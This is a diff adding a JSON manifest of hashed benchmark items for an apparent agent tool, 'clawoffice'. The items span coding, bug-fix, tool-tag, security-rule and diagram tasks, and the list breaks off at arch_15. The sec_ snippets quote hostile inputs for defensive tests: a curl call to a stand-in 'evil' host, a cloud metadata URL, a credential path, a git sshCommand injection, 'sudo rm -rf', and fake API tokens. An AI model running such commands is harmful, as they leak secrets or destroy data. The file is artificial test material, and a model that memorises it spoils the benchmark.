@@ -1,0 +1,902 @@
+[
+  {
+    "id": "swift_01",
+    "prompt_sha": "97360247c1e03dc5e312debfe1bf14bb7e6a85d5d0507648c2418258c541caa8",
+    "sol_sha": "097c13bf4698c8b0bc0b5c6ec3edbf312337c27d2b2124942fab300918a86df1",
+    "prompt_snippet": "implement `func rleencode(_ s: string) -> string` in swift so `\""
+  },
+  {
+    "id": "swift_02",
+    "prompt_sha": "42a51728f04aa659fec9fa73e9d3cf2f7571570c12b815d5aa3e442c2ccce282",
+    "sol_sha": "2af1e0d1b3e0bf40616efe7d5a8fc02f2b887839ea5819b9069413978f24dda6",
+    "prompt_snippet": "implement `func isbalanced(_ s: string) -> bool` handling `()[]{"
+  },
+  {
+    "id": "swift_03",
+    "prompt_sha": "fd695315bf33533f32a863045f6248b26b5feb43e7f58bbebb59d1e8416f95c7",
+    "sol_sha": "2a107c7da41295132fd3efac1568eb5f10e4f74526ff43d7d74a34c52263bc73",
+    "prompt_snippet": "implement `func topk(_ nums: [int], _ k: int) -> [int]` breaking"
+  },
+  {
+    "id": "swift_04",
+    "prompt_sha": "6b0c6f4f9e8f290d702e67ee647c093573a7d0164ab530c7a5caeccd7504b02d",
+    "sol_sha": "8db952e4a2f34d70c4986c8bf9ec411225e5470515af05a15ba2e6d71720cab3",
+    "prompt_snippet": "implement `func mergeintervals(_ xs: [[int]]) -> [[int]]` sortin"
+  },
+  {
+    "id": "swift_05",
+    "prompt_sha": "0f346f714bf932256b1c38755a4512448092c4ccf57576752cc11844378e992f",
+    "sol_sha": "f5ed6e8dba64a95ea0dd3f889f2badb74d7466b407d4394faeeb741db94453e8",
+    "prompt_snippet": "implement `func comparesemver(_ a: string, _ b: string) -> int` "
+  },
+  {
+    "id": "swift_06",
+    "prompt_sha": "b6aec1367203e362d375275cf21095f0e96cd36e8aef2eebc7ed129b9d3f3f8f",
+    "sol_sha": "5c568cfb1386ff757aab2bcf59a14c98a7c4df540bb1fb845923775d18e6f0e3",
+    "prompt_snippet": "implement `func utf8safetruncate(_ bytes: [uint8], maxlen: int) "
+  },
+  {
+    "id": "swift_07",
+    "prompt_sha": "1b2f0cad998ae977c938f58f31d09721cccdadfb97c663e90561bcdc4ed5c32e",
+    "sol_sha": "96d1ff3f81cc675610fcfb684d31fb619da19e91159df9ca2dc5e46076556b72",
+    "prompt_snippet": "implement `func firstjsonobject(in raw: string) -> string?` extr"
+  },
+  {
+    "id": "swift_08",
+    "prompt_sha": "1a2a8c50661bfdc70d76b404ece0e51ca31c74c3ab1460b6dc70acda7f416bd2",
+    "sol_sha": "beacd5b3861383e90f684bd0b5239a4c130c643f20da6c43effb283f52abd070",
+    "prompt_snippet": "implement `func fnv1a64(_ text: string) -> uint64` using standar"
+  },
+  {
+    "id": "swift_09",
+    "prompt_sha": "59fbf11f45fdba5c2980e39de64d076c13edb0dd0c7302f63ab57abacdc49642",
+    "sol_sha": "3aab4d5a6258773322d7701552deda1c13e300e622a397f3deb6f675e7b96898",
+    "prompt_snippet": "implement `func isinsideroot(_ candidate: string, root: string) "
+  },
+  {
+    "id": "swift_10",
+    "prompt_sha": "ef62db592fc0c8e59d1310d5daf546b09b24baed99ef79c4400d895af6057bc3",
+    "sol_sha": "679ee43f073428cc7a4d6a8b66bf2a0f82249a96810886e5c248c747852e80ce",
+    "prompt_snippet": "implement `func toposort(nodes: [string], edges: [(string, strin"
+  },
+  {
+    "id": "swift_11",
+    "prompt_sha": "c2bfd78d1e069c00e820b63006c7054ad072ced8652976b0723c83f1bda49605",
+    "sol_sha": "f3b1d090c1acd0e35909da00d92bdaa5e37a639ff502f9837c55d6298f577f56",
+    "prompt_snippet": "implement `func ewma(prev: double, sample: double, alpha: double"
+  },
+  {
+    "id": "swift_12",
+    "prompt_sha": "087ecebff45a27a7683e3b12dc4fb7eeab528fe4415e7e412f8daafbeee65495",
+    "sol_sha": "20bdae0caa614ad512f17270a9c6701d81c4c7d487a85f194535e7abcddd82cb",
+    "prompt_snippet": "implement `func decodef16bits(_ bits: uint16) -> float` converti"
+  },
+  {
+    "id": "swift_13",
+    "prompt_sha": "fb2ec85b3ffe5f25dea186c2deff7f2131e63b79154fdfe64e202265e4d05455",
+    "sol_sha": "c0b1997b528f8c8e4106291508e91375f84ea64904593b5c8839b1280d4db2a7",
+    "prompt_snippet": "implement `func shouldallowswitch(last: timeinterval, now: timei"
+  },
+  {
+    "id": "swift_14",
+    "prompt_sha": "2b3f214e3e7163a08795120c55c9d91996f6f222c07f99cdf1370e7085867724",
+    "sol_sha": "2be4eac9039b822e4f20459304edb877e6524a90a8168c2caf268a32a1469efd",
+    "prompt_snippet": "implement `func appendring(_ buf: [string], item: string, maxcou"
+  },
+  {
+    "id": "swift_15",
+    "prompt_sha": "af109fa9bdeb9c3c0b082b67d51040a60759efedbf28c667101d10a02357ad57",
+    "sol_sha": "1463967f469e6584ef2e8b9728236d3e074435e50f46b21fac498c1873e839e6",
+    "prompt_snippet": "implement `func cachehitpercent(cached: int, totalinput: int) ->"
+  },
+  {
+    "id": "py_01",
+    "prompt_sha": "c98cb939a047164aff9919f99954be064112ad4aae62be8524204da0abbcae04",
+    "sol_sha": "fed308b0ba4e493b5e008737dfa1ecd04b6dc1ddff9404e6c8414ff1778107cf",
+    "prompt_snippet": "write `class lrucache` supporting `get(k)` (-1 if missing) and `"
+  },
+  {
+    "id": "py_02",
+    "prompt_sha": "aaa64cced46c62c0ee44c24e9785a17c5f6b1486f50a7198c5bd5e03ff451d6c",
+    "sol_sha": "b5d5b9942c34f5bd1c7323fcf8182090b487517cbba9c2d99e503ad1f14e0c84",
+    "prompt_snippet": "write `parse_sse_events(raw: str) -> list[str]` joining multi-li"
+  },
+  {
+    "id": "py_03",
+    "prompt_sha": "04a0dd316840cccf87fe45b1c6e3389a2984aa5f34ad29248871244699ec7ca8",
+    "sol_sha": "146b966741b2939c8b2644ac689724ff8ef26affd8c7691dcc123d138f79b1da",
+    "prompt_snippet": "write `tr_trigrams(text: str) -> set[str]` mapping `i->\u0131`, `i\u0307->"
+  },
+  {
+    "id": "py_04",
+    "prompt_sha": "ea54757aa67d6c77d6093cc89e52cb81f3d9b28e44c12e7bdf7af6e9557c8f05",
+    "sol_sha": "ebff3bceff0ef92be3f130102ecb9baa81c4895291b807e029af8d6cb769f15a",
+    "prompt_snippet": "write `rrf_fuse(lists: list[list[str]], k: int = 60) -> list[str"
+  },
+  {
+    "id": "py_05",
+    "prompt_sha": "ccb5776ad43ac2cfd4f26fb6f068263ac9bd9382fb2b918e2a76b8e9feb0afb3",
+    "sol_sha": "bc12d65e914f69de297e60e61301dec5e2cb0e1697c679cbc48b5c7e5be656ca",
+    "prompt_snippet": "write `class slidingwindow` allowing at most `limit` events in a"
+  },
+  {
+    "id": "py_06",
+    "prompt_sha": "6e835df4abd7a5ed64e9a7e05475deae2efbecd7dd44f27721d7c1098b74981b",
+    "sol_sha": "ee7aae269160b69abf8b5c33e6ce18ddc4758c490cbfe2e56748a64b074277bd",
+    "prompt_snippet": "write `sh_quote(s: str) -> str` escaping posix single quotes ide"
+  },
+  {
+    "id": "py_07",
+    "prompt_sha": "b19f070658ca681bff825260b79f4826ad9c833a6027a110d91844c2c09efa4a",
+    "sol_sha": "bfaad60c56aa0e0a6c40b4400af731fcba65fda2e414740b0d55084445222bfa",
+    "prompt_snippet": "write `conflicts(lock_a: str, lock_b: str) -> bool` returning tr"
+  },
+  {
+    "id": "py_08",
+    "prompt_sha": "d0f00d708a6a06535a19d89e2df042450812ab21533ddd953fcd5d7cb5ec04cc",
+    "sol_sha": "20b0bf9393ff86ec99fe74b451e0b79e473764d83fbd88b77e1ab4337d922287",
+    "prompt_snippet": "write `verify_bearer(header: str, secret: str) -> bool` using `h"
+  },
+  {
+    "id": "py_09",
+    "prompt_sha": "998226616418cab754fd88c1c1b36719fd6b979f7ea519c46757e9efd8dfd3c4",
+    "sol_sha": "b6fe6b8a62debd1e6f5bb40895653f8fd7a2f48ada9fa34c34ad7531e05f6302",
+    "prompt_snippet": "write `cosine_sim(a: list[float], b: list[float]) -> float` retu"
+  },
+  {
+    "id": "py_10",
+    "prompt_sha": "c03427a985651bc7fa6edc6bfdfecaccbc0358ceaeb4e256d9342b2491b6fa93",
+    "sol_sha": "1734bcc612e0a735590896b456c360d61dc0c50d3490821b4be46d240d5d0e47",
+    "prompt_snippet": "write `valid_patch_hunk(old: str, new: str) -> bool` checking no"
+  },
+  {
+    "id": "py_11",
+    "prompt_sha": "a24babffc644ce3e5507a28c5e6ff64cc64d8cc0ed7847f0495fa5c6d4b76ac9",
+    "sol_sha": "dc567b25f034a9a122d11043d1995f3f9cc9b02a92c0b618fa2e914d325e52d2",
+    "prompt_snippet": "write `weighted_rrf(fts: list[str], vdsp: list[str], dense: list"
+  },
+  {
+    "id": "py_12",
+    "prompt_sha": "c31f3c4a1120c9e112af0ebf9471e5c0e283bf1be0fb11c3955b56ee5066fd17",
+    "sol_sha": "8f65e2e29c1f07cdc38154ccb6e0335361179454fe55d1049013e347c2072182",
+    "prompt_snippet": "write `coerce_int_arg(val, default: int) -> int` converting int/"
+  },
+  {
+    "id": "py_13",
+    "prompt_sha": "fba155c64893bf781e07d346e7338493858e355fe872d964ca2a19534e2f89e4",
+    "sol_sha": "7c41d526eeca581e48f1f20fe8174cc500890052638ff64fe372b0b66d0b0203",
+    "prompt_snippet": "write `has_cycle(nodes: list[str], edges: list[tuple[str, str]])"
+  },
+  {
+    "id": "py_14",
+    "prompt_sha": "dd4d965bef23b33e0f90b57ae6b41c03911e25e48f79d2018590bc280076f116",
+    "sol_sha": "88519de8e4b70a18be0697e668b878e502f18aa5058847414113ed1ce360cc28",
+    "prompt_snippet": "write `intersect_intervals(a: list[tuple[int, int]], b: list[tup"
+  },
+  {
+    "id": "py_15",
+    "prompt_sha": "f655022b84b96d6bc7f92f1a8ccaf100c8d54f13b6fe52742edd45aeb88caaa7",
+    "sol_sha": "5b02332110e9f50806c0a539cff58e16f72ffdf8c9e0ac337f845b2b3eeb3429",
+    "prompt_snippet": "write `backoff_delay(attempt: int, retry_after: float | none, ca"
+  },
+  {
+    "id": "bug_01",
+    "prompt_sha": "da2a3ea2c3f627cefab259e48e8d0abeef114f89ad56547728ad9db2ff9bdf25",
+    "sol_sha": "88c387348f7df292c17a202730142374b2c1db19b2ef98e883b2c18ac9cc1b08",
+    "prompt_snippet": "fix ed25519 seed extraction that slices `.suffix(32)` (reading t"
+  },
+  {
+    "id": "bug_02",
+    "prompt_sha": "938d6d4816e5ba996f85961bc08e974fe2b403ff445fe5fe73d332d30d457591",
+    "sol_sha": "3993433ed9bbf1220cb449f6c4fc2116fc51d79ffe98fe317fe84f7b5ed75432",
+    "prompt_snippet": "fix `extractoutput` so an unclosed `<think>` does not truncate a"
+  },
+  {
+    "id": "bug_03",
+    "prompt_sha": "1d7a569c0fd0b3bf5cafba8f093911ce0420d85586294c6d013258c74bbaa6d9",
+    "sol_sha": "8c311d8612155a80f88f41430748854da989a8f02a9a6f55c47349e0472bc5de",
+    "prompt_snippet": "guard prefix slice so end < start never traps on out-of-order ra"
+  },
+  {
+    "id": "bug_04",
+    "prompt_sha": "86b5c9e14930949b25feb93a9c3ce2feb487d7e76c2cad7e0b1cc2d53086d61e",
+    "sol_sha": "88ccdb0034b16b78b3724936c585233731dd7f46d84346a409a9dc8d60ce9376",
+    "prompt_snippet": "preserve the first block when splitting debate transcript by `\\n"
+  },
+  {
+    "id": "bug_05",
+    "prompt_sha": "230eb6f71dc2e7ed1df34c6647210b31002159a4a21dc2df80a80d597844408b",
+    "sol_sha": "2b05e1a71c871cbc60e14e68b891b7d78a18c2c40de859082302d4e6a068940d",
+    "prompt_snippet": "ensure totaltokens counts `input + max(output, reasoning)` witho"
+  },
+  {
+    "id": "bug_06",
+    "prompt_sha": "ea4231cc656a691def349db326c06b958e84eef4954000874578c407bf91558a",
+    "sol_sha": "22b7918a6b8a30b5be33603fa827fd3eecd9b5ddc591900590bdaba6b64e72d3",
+    "prompt_snippet": "drain stdin/stdout/stderr safely using `subprocess.run`."
+  },
+  {
+    "id": "bug_07",
+    "prompt_sha": "92edbf637fd7aa5b029547086703a9d6634b553e4a7af95bbcd8fa4c8475ba9f",
+    "sol_sha": "6ed1ae6ef7f6092b5159320fe9adbfb596362616be037da8e295739d1eb3966c",
+    "prompt_snippet": "resolve symlink components before collapsing `..`."
+  },
+  {
+    "id": "bug_08",
+    "prompt_sha": "1a29404f1d7b431b5b2518c9dc6c64743273741cc4a9c6fec596c267effabdd5",
+    "sol_sha": "e11f7789c02442cd9a9c32fc635c9ca0f14ca016107838ef5a4401968cb7c9ca",
+    "prompt_snippet": "block `https -> http` redirect even on matching host."
+  },
+  {
+    "id": "bug_09",
+    "prompt_sha": "77d0dac0734df65209cf9060843d30fc855c0e1ed125083a35416af853b5c961",
+    "sol_sha": "5881033b232f072d119284eb052718ad0d590fd799539db18e6d614644c881d3",
+    "prompt_snippet": "use bounded `asyncio.wait_for` rather than busy `time.sleep` pol"
+  },
+  {
+    "id": "bug_10",
+    "prompt_sha": "e3a99a6a7534abfc7f35b97831682b410e89acd0ac000704888a050434a80887",
+    "sol_sha": "72a428419838bde9e9de72b15857a35c7598837dd232f792b3d21c4ad7d5348f",
+    "prompt_snippet": "clear inherited secret if endpoint origin changed for same conne"
+  },
+  {
+    "id": "bug_11",
+    "prompt_sha": "521e4c15227a61c6241a5afe1413d2bbe09ead64d0e4619b960da66a2ca36db9",
+    "sol_sha": "34f5e8712d8df9e374595255b1124842b9aa33df94bfcb7bf9d6dcd87ae85115",
+    "prompt_snippet": "escape literal `%` in `string(format:)` or interpolate safely so"
+  },
+  {
+    "id": "bug_12",
+    "prompt_sha": "7f94b06197fcc0b57aead6792637c8f14adf223b33c30f3bb0f88b36aee11d6f",
+    "sol_sha": "b755bd57e4b5e958b5a840404889a90bc0889a15aa629d63dea14e537231ae0c",
+    "prompt_snippet": "reject writes whose content re-injects `[secret_env_*]` redactio"
+  },
+  {
+    "id": "bug_13",
+    "prompt_sha": "9504088decc3b3c50cc85b10da9aea2df35faf9c7aae8a0e1f244f207b20505d",
+    "sol_sha": "1596162bbf6f69e1a6a48950371d531a40c401a9b124639af96bbf81b09bd213",
+    "prompt_snippet": "force `temperature = 1.0` whenever `thinking` block is attached "
+  },
+  {
+    "id": "bug_14",
+    "prompt_sha": "02d94d2cd81f97556845686f948f8c0b7011a21a320caacc02545e3747ee08e4",
+    "sol_sha": "ba934d2a2f1e53821c4dfa5282bdf687480321f3b003c73be79e6728fb53928b",
+    "prompt_snippet": "convert corpus db to `pragma journal_mode=delete` after `wal_che"
+  },
+  {
+    "id": "bug_15",
+    "prompt_sha": "883b2a76913eaa2d7a6d2727ed6c359f65861925ab588f83f2b17d1339403e1d",
+    "sol_sha": "ae4e3aaadf2d4fde9e752d57f6bbfaa7519b518a6158435aff104c6e7321e8f1",
+    "prompt_snippet": "stop retrying stream stall 504 watchdog timeouts as normal trans"
+  },
+  {
+    "id": "tool_01",
+    "prompt_sha": "3a74cbb8664dee35ea946104dae1db0aa4d8505f173e360897d3555f17d85abb",
+    "sol_sha": "9a09e46bc15fafd21775c2c73f41a61fdc97b7df1867b247613e47b52b371d3c",
+    "prompt_snippet": "emit exact valid clawoffice tool tag for `read_file` operation."
+  },
+  {
+    "id": "tool_02",
+    "prompt_sha": "c933797e45215a051d12b0d8b705329f5a3d8a30f289b7de2291f727af3bbbdb",
+    "sol_sha": "59a617ccea9b18b81114cc4a9493bca65b62240c2d8fd0fa1907019ef6f4fcb3",
+    "prompt_snippet": "emit exact valid clawoffice tool tag for `patch_file` operation."
+  },
+  {
+    "id": "tool_03",
+    "prompt_sha": "c933797e45215a051d12b0d8b705329f5a3d8a30f289b7de2291f727af3bbbdb",
+    "sol_sha": "e6c03d32b31f7885e6cad16486fff9825c95f66dfa36697a02750e168d4fa9a5",
+    "prompt_snippet": "emit exact valid clawoffice tool tag for `patch_file` operation."
+  },
+  {
+    "id": "tool_04",
+    "prompt_sha": "7110f832a9cc8037c17df95040e01cb44a34734f5cbde40e8c9918650940fc9b",
+    "sol_sha": "23dc33dd5e9f954fffd65b5134a3d1447de6a92cdad2f5aa6fb30c4976b0249b",
+    "prompt_snippet": "emit exact valid clawoffice tool tag for `search_code` operation"
+  },
+  {
+    "id": "tool_05",
+    "prompt_sha": "89f7723d0bd89855d1578e062f8149c7a53c963f2d5b699e33064f9c10f815d4",
+    "sol_sha": "56992187a9f91f9092e7ed21b0b7b3eb9c3df15e8c8ae2c45298416bff6e0d32",
+    "prompt_snippet": "emit exact valid clawoffice tool tag for `delegate` operation."
+  },
+  {
+    "id": "tool_06",
+    "prompt_sha": "b834a433cfe25ad123dc8973b4b7cb50e4ceca8d54d918fe2f68323bdaa347e2",
+    "sol_sha": "8e37f2f3222aaf379d27ca438a310f4716f123df4fc89a9e294be1e94f3f0e07",
+    "prompt_snippet": "emit exact valid clawoffice tool tag for `create_plan` operation"
+  },
+  {
+    "id": "tool_07",
+    "prompt_sha": "063ca2502b07be47f5bc2ff97c44d74c0cc4e6248c97ae97d4da58a7b6ff5bb5",
+    "sol_sha": "86cc1b0a7180c15ab701bedfcb9a9ba9db038ad98548a634417703a06fe2aff2",
+    "prompt_snippet": "emit exact valid clawoffice tool tag for `shell` operation."
+  },
+  {
+    "id": "tool_08",
+    "prompt_sha": "725487408894dbc498fff4ccb5caa3a9a2c43559481d10ad71792843940b4fe1",
+    "sol_sha": "ca6289229963dc51a1e3239d4f5baaef99ecb343dc71cedfd2aedf5bb2f13067",
+    "prompt_snippet": "emit exact valid clawoffice tool tag for `use_connector` operati"
+  },
+  {
+    "id": "tool_09",
+    "prompt_sha": "fa6a51c27d6ecca8485fef748264510dedbd74f1e4cb11f28df3ae0e6c9afea1",
+    "sol_sha": "1eb6e56e625c2481e8551e8c82777f6ba81157314d7e116ec545a7bea0dbaf9e",
+    "prompt_snippet": "emit exact valid clawoffice tool tag for `run_swarm` operation."
+  },
+  {
+    "id": "tool_10",
+    "prompt_sha": "f14e819818b1de4670281581c54726e7e371d20be083a823d47d4fe1bbb8f6ca",
+    "sol_sha": "6b3c301b4724726a01c611af77a4c696f5a8710cb54170c67d2484643201eb4a",
+    "prompt_snippet": "emit exact valid clawoffice tool tag for `update_task` operation"
+  },
+  {
+    "id": "tool_11",
+    "prompt_sha": "79b89ab35b0f49a954c4ef5b5d02e6a4cca39d9299c29672b70847b714e2dcf9",
+    "sol_sha": "d49d09a666f129c5477741552a944f73e589cb667ba300b3e75e09902f839a72",
+    "prompt_snippet": "emit exact valid clawoffice tool tag for `invoke_deferred_tool` "
+  },
+  {
+    "id": "tool_12",
+    "prompt_sha": "79b89ab35b0f49a954c4ef5b5d02e6a4cca39d9299c29672b70847b714e2dcf9",
+    "sol_sha": "bb0a8bf6ee300f6f449cf6519045df0b5ec3e606ea7b6eb8f54a7cd4e8166d63",
+    "prompt_snippet": "emit exact valid clawoffice tool tag for `invoke_deferred_tool` "
+  },
+  {
+    "id": "tool_13",
+    "prompt_sha": "79b89ab35b0f49a954c4ef5b5d02e6a4cca39d9299c29672b70847b714e2dcf9",
+    "sol_sha": "3db88c90f51a58bb95f4fd874c38ad41b0e47ad7dd99127c699b7177513afa85",
+    "prompt_snippet": "emit exact valid clawoffice tool tag for `invoke_deferred_tool` "
+  },
+  {
+    "id": "tool_14",
+    "prompt_sha": "79b89ab35b0f49a954c4ef5b5d02e6a4cca39d9299c29672b70847b714e2dcf9",
+    "sol_sha": "7aca8e12c7ed96ae44d26216075ebbe3842af7df4caf0449a928b8d462d905ea",
+    "prompt_snippet": "emit exact valid clawoffice tool tag for `invoke_deferred_tool` "
+  },
+  {
+    "id": "tool_15",
+    "prompt_sha": "7e49b4cfc8a1f8937eb818b12bdd8e0763150c7f535fca1332038445469e88c4",
+    "sol_sha": "1adb9443073a6cb6ada70876d988f4872f9d7914cb7a3ad1d05f4f43d93b365c",
+    "prompt_snippet": "emit exact valid clawoffice tool tag for `activate_skill` operat"
+  },
+  {
+    "id": "sec_01",
+    "prompt_sha": "2af39ce2e8a50ac538c50766ea5b134713ee65906eb1b3f850c55a888b89466d",
+    "sol_sha": "fed77beb53409c35df9ed9034781c8d21e0afe2e292a9a99ae4234e5e879f85c",
+    "prompt_snippet": "enforce clawoffice security rule for input: bearer tok_xyz123456"
+  },
+  {
+    "id": "sec_02",
+    "prompt_sha": "646553e390c5c3186a9a603c2eb5093c8765ed7f13aab77e8bb58462731b0932",
+    "sol_sha": "2eb98a762a270a931f3bbf29625d1df7e2ae2284ed8b78263c3454de74024e04",
+    "prompt_snippet": "enforce clawoffice security rule for input: curl https://evil.tl"
+  },
+  {
+    "id": "sec_03",
+    "prompt_sha": "b93f08b829e4cfd8118cd15494a787d4e543d761882fde642020747dc50e9ea6",
+    "sol_sha": "57cab3db7d20a672f00533c6314042fad6a5b592626a410a0694004a4d670f44",
+    "prompt_snippet": "enforce clawoffice security rule for input: http://169.254.169.2"
+  },
+  {
+    "id": "sec_04",
+    "prompt_sha": "082e2a9d7e046878444914533cd479876dcf2dbb7f0eeee96ba71e7e1eaccd49",
+    "sol_sha": "334d2d3471f1ea7c8c7958d74f5fb1c3dacb71792056934fa026e68ae94c1ebc",
+    "prompt_snippet": "enforce clawoffice security rule for input: ~/.openclaw/identity"
+  },
+  {
+    "id": "sec_05",
+    "prompt_sha": "e0d283de61194d3db7d3f9f7d3c0ccc26886b936eb273fd3022762adb2b77772",
+    "sol_sha": "cdac2dc1a10dddfc512600bb437614d05956aae1ffe2a6a984cbe99df00ff5b6",
+    "prompt_snippet": "enforce clawoffice security rule for input: git -c core.sshcomma"
+  },
+  {
+    "id": "sec_06",
+    "prompt_sha": "5eca66ecacc3345e7cb15045c7dc02aade22dfc8a3b30b32d26cbebc803dd4f4",
+    "sol_sha": "abf3ab0dbd833d84a8bf971c95efdb76445bd6a6aa5def49dd787c7d7224f35c",
+    "prompt_snippet": "enforce clawoffice security rule for input: tail -f /tmp/app.log"
+  },
+  {
+    "id": "sec_07",
+    "prompt_sha": "2bd3de8c73390978ce719da6014e145e0f95736244b3bd7f580851bc8af8e2b3",
+    "sol_sha": "a52b1d3fe32022edf70507e5e223061595d43e58644eebb391ea7104c3399342",
+    "prompt_snippet": "enforce clawoffice security rule for input: env sudo rm -rf /tmp"
+  },
+  {
+    "id": "sec_08",
+    "prompt_sha": "01809079750995860745d189ebca93127820ff0fe45a560f5b233d361277de5a",
+    "sol_sha": "5b14fdd0a5ddfc6d04f7a7d56fe93d232f7002c8cc76eb51c178517e813bd048",
+    "prompt_snippet": "enforce clawoffice security rule for input: https://api.com -> h"
+  },
+  {
+    "id": "sec_09",
+    "prompt_sha": "c2ab4ed4c4dc97dbf01ca563f44c0cccd891607285f59dc88d6e4a75167a63fe",
+    "sol_sha": "61d45381ab35a30579cae1cf73fe5c6a25346dcae09a3ba4823c80dfa55d0d49",
+    "prompt_snippet": "enforce clawoffice security rule for input: slug:billing endpoin"
+  },
+  {
+    "id": "sec_10",
+    "prompt_sha": "b772cef76e9be24186d0d255161d57a600280e1fc0b4da03085fed53a761d637",
+    "sol_sha": "fed77beb53409c35df9ed9034781c8d21e0afe2e292a9a99ae4234e5e879f85c",
+    "prompt_snippet": "enforce clawoffice security rule for input: ghp_1234567890abcdef"
+  },
+  {
+    "id": "sec_11",
+    "prompt_sha": "06d69f70b64ae4e1d671487051e0f19104e91c6b7abf6c21fdb4426f52d84e36",
+    "sol_sha": "bd694983d8a7ba120f4d9922e059077c9033c5ebce84b24389b5f252b6f58821",
+    "prompt_snippet": "enforce clawoffice security rule for input: sk-ant-api03-secretk"
+  },
+  {
+    "id": "sec_12",
+    "prompt_sha": "f804c0993d258403fc375111e7f458b30a018d1cdf431ee050d2049434024de6",
+    "sol_sha": "8ca1837f2a5d76ec6fb8eda29d693b74fa1de1654dc28345d4276b3cbce2387e",
+    "prompt_snippet": "enforce clawoffice security rule for input: http://127.0.0.1:876"
+  },
+  {
+    "id": "sec_13",
+    "prompt_sha": "8691f61383ecf86f0301df2b322e7d3ca88b1a77b95198b0d696d9752822de7c",
+    "sol_sha": "cddf84b6636edd709596f690a5406663ebac5eaf9969e18a022749c4bcf9548e",
+    "prompt_snippet": "enforce clawoffice security rule for input: writeback:[secret_en"
+  },
+  {
+    "id": "sec_14",
+    "prompt_sha": "70c95bcd52591fcc32170491802855f22acc592851803f8842b8ccccc7332847",
+    "sol_sha": "c73f68eb28e59a276d52b4ef17d61202133849bae07d1bbc8c00c0f9afcd1bc9",
+    "prompt_snippet": "enforce clawoffice security rule for input: keychain:api_key_scr"
+  },
+  {
+    "id": "sec_15",
+    "prompt_sha": "24587478969c39de280552044e53cae551885ea9bd3c50b0a4f4752cda79aacd",
+    "sol_sha": "308486aabcb3fde3ed24ed90820d20e64c6972e184ca0e10b98f63ec50181c77",
+    "prompt_snippet": "enforce clawoffice security rule for input: bridge_depth:1 -> ar"
+  },
+  {
+    "id": "arch_01",
+    "prompt_sha": "4b7730ee7d0ad771d9b09ccbc2f273ef8da603c5d5037aa2611d7e4c9b76d98a",
+    "sol_sha": "53fd764206d94ad34b8b63e91934722b549c21f84ec5ebceccf3ca852b4b6475",
+    "prompt_snippet": "produce valid mermaid v12 diagram describing clawoffice subsyste"
+  },
+  {
+    "id": "arch_02",
+    "prompt_sha": "7e2ae185dd7784715b3d58ac0f47da74e857e3fb3b6e29537f6dda1e5b64ed38",
+    "sol_sha": "975aa49d275f174f8592d78e33bb12a94648f7057fc49d9a9ef600fdd8d69daf",
+    "prompt_snippet": "produce valid mermaid v12 diagram describing clawoffice subsyste"
+  },
+  {
+    "id": "arch_03",
+    "prompt_sha": "8ea32c70fca4e25a0f8991c57df4a447975aed2620d83afe6ce6b0b37a776f8a",
+    "sol_sha": "20cbf907b74f780752980c338fed30555045206133a417463c492f0b653bd219",
+    "prompt_snippet": "produce valid mermaid v12 diagram describing clawoffice subsyste"
+  },
+  {
+    "id": "arch_04",
+    "prompt_sha": "c77b85309ed464422b3606e38ba3a21032b22d4ddaae8cc4cbaa26f4850feb7b",
+    "sol_sha": "3d356f99268e45eee8ffa31912c00311854f4ae130f353f64f275abaab5e7c86",
+    "prompt_snippet": "produce valid mermaid v12 diagram describing clawoffice subsyste"
+  },
+  {
+    "id": "arch_05",
+    "prompt_sha": "877ac73dd22122b241dac6698b16b74982dfb8ad64127166b50bf6d370883101",
+    "sol_sha": "88aa2e5f079dd4c9c70f58386bf317569f12a5a679f3d2596956da5d1fb84d19",
+    "prompt_snippet": "produce valid mermaid v12 diagram describing clawoffice subsyste"
+  },
+  {
+    "id": "arch_06",
+    "prompt_sha": "a38f6820619e51750db662bf9840e00a5845dde50a2614e6c8ed613bfbedbe62",
+    "sol_sha": "a8a3273689e7978e9e3e203b1954b5c3de3d755cfb7b170e6f2f2c53a3ced5e2",
+    "prompt_snippet": "produce valid mermaid v12 diagram describing clawoffice subsyste"
+  },
+  {
+    "id": "arch_07",
+    "prompt_sha": "80f0e9c3b74682f538ce77ae821d664bdd2ca80bd325546fe27a2e6457aa96cc",
+    "sol_sha": "3ca0c0db6bed79844c014a2031d86d27da4b38fbdd5ba98a859a24374210b9fe",
+    "prompt_snippet": "produce valid mermaid v12 diagram describing clawoffice subsyste"
+  },
+  {
+    "id": "arch_08",
+    "prompt_sha": "5796c1598fd072e5fed3b3da77716ece13892bf7d621754e6ff2a8eeec7c40db",
+    "sol_sha": "1c0091e059b4c3c17e88082534ac794c6b813f0c6d338bb333b6511c760cecec",
+    "prompt_snippet": "produce valid mermaid v12 diagram describing clawoffice subsyste"
+  },
+  {
+    "id": "arch_09",
+    "prompt_sha": "f55df1a65e20d00c7f675bd1f3d65b02f0325cf1d79eda1658bd7ddc2dc00811",
+    "sol_sha": "65f1c286d32a9d136295fdd59a71beade71d73581c25676955d035163bab891d",
+    "prompt_snippet": "produce valid mermaid v12 diagram describing clawoffice subsyste"
+  },
+  {
+    "id": "arch_10",
+    "prompt_sha": "7828a66ba5a4311a1bcd61111ccf04bc707d1fa2fe1800c2619fc630fea73833",
+    "sol_sha": "f99ea1af69f6515ce7e569bfda6a72b0562e8d82c78cf15b075f908b5dd3edde",
+    "prompt_snippet": "produce valid mermaid v12 diagram describing clawoffice subsyste"
+  },
+  {
+    "id": "arch_11",
+    "prompt_sha": "468fb74e32545f92efa89ed11b54ec8959c0a1102d4d2b131afd8d5ace156838",
+    "sol_sha": "da8f983b3166a6103a21e77735d0a9c2dda28f1170a14f7eeedea1cec4c0cea3",
+    "prompt_snippet": "produce valid mermaid v12 diagram describing clawoffice subsyste"
+  },
+  {
+    "id": "arch_12",
+    "prompt_sha": "819404caf30d8c13592ce1c79ea34c682f95830e29887f0c30eecad79596f5c0",
+    "sol_sha": "8a9978cfdb36fce7e29ccd88727e70c4ef188378917506e67921e4cff1fdbd77",
+    "prompt_snippet": "produce valid mermaid v12 diagram describing clawoffice subsyste"
+  },
+  {
+    "id": "arch_13",
+    "prompt_sha": "69b7ed5f30763f1d41cad8dc05d203b4d6f4a348b5efed442c68118210767d66",
+    "sol_sha": "f2cfbd0211c69245f13ac4e5d4f29edd0e3ff9bbfeb88f2343ab70a421fe9ee7",
+    "prompt_snippet": "produce valid mermaid v12 diagram describing clawoffice subsyste"
+  },
+  {
+    "id": "arch_14",
+    "prompt_sha": "80e60fddbb7bd62f5dacdf3a4ae8fe688a4a593f8e5ce3d059a5bc444b549922",
+    "sol_sha": "6b8ad2a52ee7e1b37c7a7e71158c0476471d8dd7bed78e03fd8e2df207664be6",
+    "prompt_snippet": "produce valid mermaid v12 diagram describing clawoffice subsyste"
+  },
+  {
+    "id": "arch_15",
